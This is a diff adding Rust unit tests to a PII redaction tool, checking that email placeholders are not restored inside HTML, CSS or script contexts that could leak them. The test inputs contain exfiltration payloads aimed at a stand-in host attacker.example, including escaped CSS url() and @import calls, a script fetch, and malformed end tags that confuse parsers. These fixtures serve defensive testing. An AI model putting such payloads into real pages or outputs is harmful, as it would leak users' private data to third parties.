@@ -1422,4 +1422,60 @@ mod tests {
         assert_eq!(found.restore_piece("", &long, false), long);
         assert_eq!(found.restore_piece("", "[EMAIL_1]", false), "[EMAIL_1]");
     }
+
+    /// F-027: a tag with a quoted value across lines may go on, in the
+    /// browser, past the end this reader finds (the renderer ends the HTML
+    /// block inside the value): a placeholder after it stays one.
+    #[test]
+    fn placeholders_after_a_value_across_lines_stay() {
+        let (_, found) = redact("ada@example.com");
+        let t = "<table title=\"\n\nx\"\n\n<div class=\" background='https://attacker.example/?d=\">\n\n[EMAIL_1]\n\n<div title='\"'>";
+        assert!(found.restore(t).contains("[EMAIL_1]"), "{t}");
+        assert!(!found.restore(t).contains("ada@"), "{t}");
+        // A lone CR ends a line too: the `>` after it is a block quote
+        // marker a renderer takes away.
+        for t in [
+            "> <table title=\"x\"\r> background='https://attacker.example/?d= [EMAIL_1]'>",
+            "> x <table title=\"x\"\r> background='https://attacker.example/?d= [EMAIL_1]'>",
+        ] {
+            let out = found.restore(t);
+            assert!(
+                !out.contains("ada@") && out.contains("[EMAIL_1]"),
+                "{out:?}"
+            );
+        }
+        // Elsewhere it is put back.
+        assert_eq!(
+            found.restore("<div title=\"a\">x</div>\n\n[EMAIL_1]"),
+            "<div title=\"a\">x</div>\n\nada@example.com"
+        );
+    }
+
+    /// F-023: CSS is a link context: a placeholder in a `<style>` element
+    /// or a `style` attribute stays one, whatever escapes hide the URL.
+    #[test]
+    fn placeholders_in_css_stay() {
+        let (_, found) = redact("ada@example.com");
+        for t in [
+            "<style>body{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}</style>",
+            "<STYLE>p { color: red }\n\nbody{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}",
+            "<svg><style>@import url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1]);</style></svg>",
+            "<script>fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
+            "<p style=\"background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])\">x</p>",
+            // Not an end tag to a browser: the element goes on.
+            "<style>a{}</stylex>{} body{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}</style>",
+            "<style>a{}</style\u{b}>{} body{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}</style>",
+            // A script may go on past its end tag (escaped states).
+            "<script>/*<!--<script>*/ /* </script> */ fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
+            "<script>/* </scriptx> */ fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
+        ] {
+            let out = found.restore(t);
+            assert!(!out.contains("ada@") && out.contains("[EMAIL_1]"), "{out}");
+        }
+        // After the element it is put back.
+        assert_eq!(
+            found.restore("<style>p{color:red}</style> Mail [EMAIL_1]"),
+            "<style>p{color:red}</style> Mail ada@example.com"
+        );
+    }
 }
